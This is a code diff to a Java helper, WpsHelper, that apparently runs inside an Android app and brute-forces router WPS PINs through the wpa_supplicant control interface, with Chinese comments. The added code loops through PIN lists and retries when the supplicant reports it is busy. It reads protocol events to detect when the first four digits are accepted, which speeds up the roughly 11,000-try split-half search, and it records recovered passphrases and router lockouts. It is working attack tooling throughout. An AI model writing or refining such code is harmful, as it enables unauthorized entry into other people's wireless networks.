@@ -1028,10 +1028,18 @@ public final class WpsHelper {
     static void batch(String bssid, String[] pins, int perTrySec, int totalSecBudget,
                       String targetSsid) {
         Conn c = null;
+        EventReader ev = null;
         long budgetStart = System.currentTimeMillis();
         int hit = 0;
         try {
             c = new Conn();
+            /* 1.9.102：整批共用一个事件读端（每轮 ATTACH 太贵，
+             * 且 ATTACH 只推后续事件，复用不会串数据 —— runOne 会自己打标记）。 */
+            try {
+                ev = new EventReader();
+            } catch (Throwable t) {
+                System.out.println("EVENT_TAP=none reason=" + t);
+            }
             System.out.println("BATCH_START=" + pins.length);
             // 2026-11-09（P0-2 根因）：批量模式此前**从不 flush** —— stdout 是管道时
             // 会被缓冲，App 侧读不到任何行，于是"停止"要等整批跑完才可能生效
@@ -1051,7 +1059,7 @@ public final class WpsHelper {
                     System.out.println("BUDGET=exhausted");
                     break;
                 }
-                Stats st = runOne(c, bssid, pin, perTrySec, targetSsid);
+                Stats st = runOne(c, bssid, pin, perTrySec, targetSsid, ev);
                 System.out.println("PIN=" + pin + " RESULT=" + st.result
                         + " ELAPSED_MS=" + st.elapsedMs
                         + " ASSOC_COUNT=" + st.assocCount
@@ -1059,7 +1067,15 @@ public final class WpsHelper {
                         + " WPS_SESSION=" + (st.sawWpsSession ? "1" : "0")
                         + " LOG_KIND=" + st.logKind
                         + " M2D_MS=" + st.m2dToEndMs
-                        + " LOCKED=" + st.apLocked);
+                        + " LOCKED=" + st.apLocked
+                        /* 1.9.102：事件流证据（EV_*）与「协议消息可读性」。
+                         * 页面据 EV_READ 决定拆半是否还能承诺。 */
+                        + " EV_READ=" + st.evReadability
+                        + " EV_M2D=" + (st.evM2D ? "1" : "0")
+                        + " EV_AFTER=" + (st.evAfterM2D ? "1" : "0")
+                        + " EV_TERM=" + (st.evTerminal ? "1" : "0")
+                        + " EV_FAIL=" + (st.evFail ? ("m" + st.evFailMsg + "e" + st.evFailConfigError) : "0")
+                        + " BUSY_RETRY=" + st.busyRecovered);
                 /* 2026-12-03（P0 修复）：证据行**无条件输出**。
                  *
                  * 旧写法是 `if (!st.hitVerdict.isEmpty())`，于是 SUCCESS 但判词
@@ -1082,6 +1098,7 @@ public final class WpsHelper {
         } catch (Throwable t) {
             System.out.println("BATCH_END HIT=" + hit + " ERROR=" + t);
         } finally {
+            if (ev != null) ev.close();
             if (c != null) c.close();
         }
     }
@@ -1101,6 +1118,26 @@ public final class WpsHelper {
         int stages;
         /** 本轮 supplicant 日志指纹：NONE / EAP_ONLY / M2D_ONLY / M2D_THEN_MORE ... */
         String logKind = "NONE";
+        /* ---- 事件流证据（1.9.102） ----
+         * 与 logcat 并列的第二条证据源。本机 logcat 不含 WPS 协议日志，
+         * 事件流是唯一可能拿到 M2D / 终局 / FAIL 结构的地方。 */
+        /** 本轮事件流里是否见过 WPS-M2D。 */
+        boolean evM2D;
+        /** M2D 之后是否还有 WPS 消息（M3..M8）—— 前 4 位被接受的直接证据。 */
+        boolean evAfterM2D;
+        /** 是否见过 WPS-SUCCESS / WPS-CRED-RECEIVED。 */
+        boolean evTerminal;
+        /** 是否见过 WPS-FAIL。 */
+        boolean evFail;
+        /** WPS-FAIL 的结构化原因（-1 = 没解析到）。 */
+        int evFailMsg = -1;
+        int evFailConfigError = -1;
+        /** 事件流里是否见过任何 WPS-* 事件（用来判断证据通道是否有效）。 */
+        boolean evAnyWps;
+        /** 事件通道的可用性结论（READABLE / NOT_OBSERVED / UNKNOWN）。 */
+        String evReadability = "UNKNOWN";
+        /** FAIL-BUSY 后重试是否成功（-1 = 没遇到）。 */
+        int busyRecovered = -1;
         /** 本轮 WPS 相关日志正文（已压平） */
         String logText = "";
         /**
@@ -1341,6 +1378,67 @@ public final class WpsHelper {
     static final long NO_ASSOC_GIVEUP_MS = 9000;
 
     /**
+     * 清理 supplicant 里残留的 WPS 状态（1.9.102，P0）。
+     *
+     * <h3>为什么必须每次尝试后清</h3>
+     * {@code WPS_PIN} 在「上一次 WPS 流程还没结束」时返回 {@code FAIL-BUSY}
+     * （supplicant 的 wps_pin 处理里 wps 对象非空就直接拒）。历史实现
+     * **从不发 WPS_CANCEL**（全仓 0 处调用），于是：
+     * <ul>
+     *   <li>第一次之后 supplicant 可能仍停在 WPS 状态 → 后续全部 FAIL-BUSY；</li>
+     *   <li>真机现象就是「只能试第一条，后面全废」—— 用户看到的是「WPS 不正常」。</li>
+     * </ul>
+     *
+     * <p>失败也不抛出：清理是尽力而为，绝不能因为它打断批量流程。
+     *
+     * @return true = 命令被接受（回 OK）
+     */
+    /**
+     * 本机 supplicant 是否支持 {@code WPS_CANCEL}（1.9.102 实测结论）。
+     *
+     * <p>真机（OnePlus PJX110 / ColorOS 15）实测：这个 supplicant 的
+     * ctrl_iface **被厂商大幅裁剪** ——
+     * <pre>
+     *   STATUS / WPS_PIN / BSS / SIGNAL_POLL      → 可用
+     *   WPS_CANCEL / WPS_PBC / WPS_REG / DISCONNECT /
+     *   RECONNECT / SCAN / PING / LIST_NETWORKS   → "UNKNOWN COMMAND"
+     * </pre>
+     * 因此「清理 WPS 状态」在本机不可用。把它变成一个**可观测事实**，
+     * 而不是每轮白发一条命令、也不是假装清掉了。
+     *
+     * <p>取值：-1 = 还没试过；1 = 支持；0 = 本机不支持。
+     */
+    private static volatile int cancelSupported = -1;
+
+    public static boolean wpsCancelSupported() {
+        return cancelSupported == 1;
+    }
+
+    static boolean wpsCancel(Conn c) {
+        if (c == null) return false;
+        if (cancelSupported == 0) return false;      // 已确认不支持，不再白发
+        try {
+            String r = c.cmd("WPS_CANCEL");
+            String t = r == null ? "" : r.trim();
+            if (t.startsWith("UNKNOWN COMMAND")) {
+                cancelSupported = 0;
+                System.out.println("CANCEL_SUPPORTED=0 (this supplicant has no WPS_CANCEL)");
+                return false;
+            }
+            boolean ok = t.startsWith("OK");
+            if (ok) {
+                if (cancelSupported != 1) {
+                    cancelSupported = 1;
+                    System.out.println("CANCEL_SUPPORTED=1");
+                }
+            }
+            return ok;
+        } catch (Throwable t) {
+            return false;
+        }
+    }
+
+    /**
      * 单次尝试的核心。结果分四类（都有真机时序支撑）：
      *
      *   SUCCESS      出现新 netId 且已用非 WPS 的 key_mgmt 连上 —— WPS 落地，拿到口令
@@ -1366,7 +1464,50 @@ public final class WpsHelper {
      * 留空时退化为「只用 BSSID 归属」，判不出来就记「疑似」而不是「命中」——
      * 宁可少报一次命中，也不能把别人家的网络算成目标的 PIN 命中。
      */
+    /** 事件流读端（可空）。1.9.102：把控制接口的事件通道接成第二条证据源。 */
+    static final class EventReader {
+        final Conn conn;
+        final WpsEventTap.Buffer buf = new WpsEventTap.Buffer();
+        private volatile boolean running = true;
+        private Thread th;
+
+        EventReader() throws Exception {
+            conn = new Conn();
+            conn.cmd("ATTACH");          // 该连接此后只收事件
+            th = new Thread(this::loop, "wps-events");
+            th.setDaemon(true);
+            th.start();
+        }
+
+        private void loop() {
+            while (running) {
+                try {
+                    String s = conn.read();   // 自带 1.2s 超时
+                    if (s != null && !s.isEmpty()) buf.append(s + "\n");
+                } catch (Throwable ignored) {
+                }
+            }
+        }
+
+        void close() {
+            running = false;
+            try {
+                if (th != null) th.interrupt();
+            } catch (Throwable ignored) {
+            }
+            try {
+                conn.close();
+            } catch (Throwable ignored) {
+            }
+        }
+    }
+
     static Stats runOne(Conn c, String bssid, String pin, int timeoutSec, String targetSsid) {
+        return runOne(c, bssid, pin, timeoutSec, targetSsid, null);
+    }
+
+    static Stats runOne(Conn c, String bssid, String pin, int timeoutSec, String targetSsid,
+                        EventReader evr) {
         Stats st = new Stats();
         st.targetBssid = bssid == null ? "" : bssid;
         st.targetSsid = targetSsid == null ? "" : targetSsid;
@@ -1383,14 +1524,69 @@ public final class WpsHelper {
         }
         long t0 = System.currentTimeMillis();
         logClear();
+        /* 事件流打标记：只取本轮新增的协议事件（1.9.102）。 */
+        if (evr != null) evr.buf.begin();
         // WPS_PIN 是同步命令：正常时回显 PIN，失败时首字符是 FAIL
         // （FAIL / FAIL-BUSY / FAIL-CHANNEL / FAIL-INFO）。
         // 不检查的话，命令被拒也得白等满整个窗口 —— 长时间跑 11000 次时这个浪费很可观。
         String cmdReply = c.cmd("WPS_PIN " + bssid + " " + pin);
         String rp = cmdReply == null ? "" : cmdReply.trim();
+        /* 1.9.102（P0）：FAIL-BUSY 说明 supplicant 还停在上一次的 WPS 流程里。
+         * 历史实现把它直接当 CMD_FAIL 丢弃 —— 这才是「第二条起全废」的真因。
+         * 正确做法：先清掉残留状态，再重试一次。 */
+        /* 1.9.102（P0，真机取证）：**命令是否真的被接受**必须严格判定。
+         *
+         * 历史实现只判断 `startsWith("FAIL")`。而真实 supplicant 在「命令不存在」时
+         * 回的是 `UNKNOWN COMMAND`（不以 FAIL 开头）—— 于是这条被当成「已经发出」，
+         * 白等满整个 30 秒窗口，最后记 TIMEOUT。
+         *
+         * 真机实测（本机 supplicant 被厂商裁剪）：
+         *   DISCONNECT / SCAN / WPS_CANCEL / LIST_NETWORKS → "UNKNOWN COMMAND"
+         *   WPS_PIN                                        → 回显 PIN（正常路径）
+         *
+         * 现在只接受两种回复：回显本条 PIN，或 OK。其余一律判「没发出」，
+         * 并区分「命令不存在」（CMD_UNSUPPORTED）与「被拒绝」（CMD_FAIL）。
+         */
+        if (rp.startsWith("UNKNOWN COMMAND")) {
+            st.result = "CMD_UNSUPPORTED";
+            st.logText = "WPS_PIN reply=" + rp;
+            st.elapsedMs = System.currentTimeMillis() - t0;
+            st.evReadability = "UNKNOWN";
+            return st;
+        }
+        if (rp.startsWith("FAIL-BUSY")) {
+            /* 1.9.102：本机不支持 WPS_CANCEL 时清不掉状态，
+             * 只能等一小会儿再试一次；仍忙则记 CMD_BUSY（区别于 CMD_FAIL，
+             * 让上层 backoff 去处理，而不是当成「这条 PIN 不对」）。 */
+            wpsCancel(c);
+            {
+                sleep(cancelSupported == 0 ? 1500 : 300);
+                String retry = c.cmd("WPS_PIN " + bssid + " " + pin);
+                String rp2 = retry == null ? "" : retry.trim();
+                if (!rp2.startsWith("FAIL") && rp2.contains(pin)) {
+                    rp = rp2;          // 重试成功，继续走正常流程
+                    st.busyRecovered = 1;
+                } else {
+                    st.result = rp2.startsWith("FAIL-BUSY") ? "CMD_BUSY" : "CMD_FAIL";
+                    st.logText = "WPS_PIN reply=" + rp + " retry=" + rp2;
+                    st.busyRecovered = 0;
+                    st.elapsedMs = System.currentTimeMillis() - t0;
+                    st.evReadability = "UNKNOWN";
+                    return st;
+                }
+            }
+        }
         if (rp.startsWith("FAIL")) {
             st.result = "CMD_FAIL";
             st.logText = "WPS_PIN reply=" + rp;
+            st.elapsedMs = System.currentTimeMillis() - t0;
+            return st;
+        }
+        /* 除了「FAIL*」和「UNKNOWN COMMAND」，还必须确认回复里**带着这条 PIN**。
+         * 空回复（控制口抖了）说明命令没被处理 —— 不能当成已发出。 */
+        if (!rp.contains(pin)) {
+            st.result = "CMD_FAIL";
+            st.logText = "WPS_PIN reply=(no pin echo) " + rp;
             st.elapsedMs = System.currentTimeMillis() - t0;
             return st;
         }
@@ -1541,6 +1737,48 @@ public final class WpsHelper {
             // 看到 WPS-M2D 就记时间，之后若一直没进展 → 前 4 位不对，立刻收工。
             // 这一条把真 WPS 目标的单次耗时从 ~19s 压到 ~8s（拆半 11000 次才有戏）。
             if (++poll % 3 == 0) {
+                /* ---- 1.9.102：事件流优先 ----
+                 *
+                 * 本机 logcat 完全没有 WPS 协议日志（实测 0 行），
+                 * 事件通道是唯一能拿到 M2D / M3.. 的途径。
+                 * 一旦事件流给出了「M2D 之后还有消息」，就是前 4 位被接受的
+                 * 直接证据 —— 立刻收工，这正是拆半省时间的全部价值。
+                 *
+                 * 只有事件流这一轮没给出任何 WPS 事件时，才回退去读 logcat
+                 * （其它 ROM 上日志是完整可用的，不能因为本机没有就把路堵死）。
+                 */
+                boolean eventsLive = false;
+                if (evr != null) {
+                    String chunk = evr.buf.sinceMark();
+                    if (chunk != null && !chunk.isEmpty()) {
+                        WpsEventTap.Facts ef = WpsEventTap.parse(chunk);
+                        if (ef.sawAnyWpsEvent) eventsLive = true;
+                        st.evAnyWps |= ef.sawAnyWpsEvent;
+                        st.evM2D |= ef.sawM2D;
+                        st.evAfterM2D |= ef.sawAfterM2D;
+                        st.evTerminal |= ef.sawTerminalSuccess;
+                        st.evFail |= ef.sawFail;
+                        if (ef.failMsg >= 0) st.evFailMsg = ef.failMsg;
+                        if (ef.failConfigError >= 0) st.evFailConfigError = ef.failConfigError;
+                        st.evReadability = ef.readability().name();
+                        if (ef.sawTerminalSuccess) st.sawWpsTerminalSuccess = true;
+                        if (ef.sawM2D && !sawM2d) {
+                            sawM2d = true;
+                            m2dAt = now;
+                        }
+                        if (ef.sawAfterM2D) {
+                            st.logText = ef.raw;
+                            st.logKind = "M2D_THEN_MORE";
+                            st.result = "HALF_OK";
+                            break;
+                        }
+                    }
+                }
+                if (eventsLive) {
+                    /* 事件流已经在给证据，跳过这轮 logcat（省一次 exec）。 */
+                    sleep(200);
+                    continue;
+                }
                 String lt = logTail();
                 if (!sawM2d && lt.contains("WPS-M2D")) {
                     sawM2d = true;
@@ -1599,6 +1837,50 @@ public final class WpsHelper {
         if (sawM2d) st.m2dToEndMs = System.currentTimeMillis() - m2dAt;
         st.logText = logTail();
         st.logKind = logKind(st.logText);
+        /* ---- 1.9.102：把事件流证据并入本轮结果 ----
+         *
+         * 本机 logcat 完全没有 WPS 协议日志（实测 0 行），
+         * 所以事件流是**唯一**可能拿到 M2D / 终局 / FAIL 结构的地方。
+         * 这里不判定命中，只记录事实；判定仍由 WpsHitJudge 负责。 */
+        try {
+            String evText = evr == null ? "" : evr.buf.sinceMark();
+            WpsEventTap.Facts ef = WpsEventTap.parse(evText);
+            st.evM2D = ef.sawM2D;
+            st.evAfterM2D = ef.sawAfterM2D;
+            st.evTerminal = ef.sawTerminalSuccess;
+            st.evFail = ef.sawFail;
+            st.evFailMsg = ef.failMsg;
+            st.evFailConfigError = ef.failConfigError;
+            st.evAnyWps = ef.sawAnyWpsEvent;
+            st.evReadability = ef.readability().name();
+            /* 事件流里的终局成功与 logcat 里的等价：都算协议终局证据。
+             * 只做「补足」，不覆盖已有的 true。 */
+            if (ef.sawTerminalSuccess) st.sawWpsTerminalSuccess = true;
+            if (ef.sawM2D) {
+                /* 事件流给了 M2D 而 logcat 没给时，仍要能算出时序，
+                 * 否则拆半的时间判据一直是 -1。 */
+                if (!sawM2d) {
+                    sawM2d = true;
+                    m2dAt = System.currentTimeMillis();
+                }
+            }
+            /* 事件流给了 M2D 而日志没给 → 用事件结论补齐指纹，
+             * 否则「M2D_ONLY（前 4 位未被证实）」这个事实会丢失。 */
+            if (st.evM2D && "NONE".equals(st.logKind) && !st.evAfterM2D) {
+                st.logKind = "M2D_ONLY";
+            }
+            if (st.evAfterM2D && !"M2D_THEN_MORE".equals(st.logKind)) {
+                st.logKind = "M2D_THEN_MORE";
+            }
+        } catch (Throwable ignored) {
+        }
+        /* ---- 1.9.102（P0）：**每次尝试结束都要清 WPS 状态** ----
+         *
+         * 命中（协议终局成功）时不清：那时 supplicant 正在把凭据写进配置，
+         * cancel 有可能打断收尾。其余所有路径一律清，避免下一次 FAIL-BUSY。 */
+        if (!st.result.startsWith("SUCCESS")) {
+            wpsCancel(c);
+        }
         // 顺手复查一次 beacon：AP 是不是把我们锁了（0x1057）。
         // 这是「跑了半天忽然打不动」最常见的原因，必须每次都能看到。
         try {
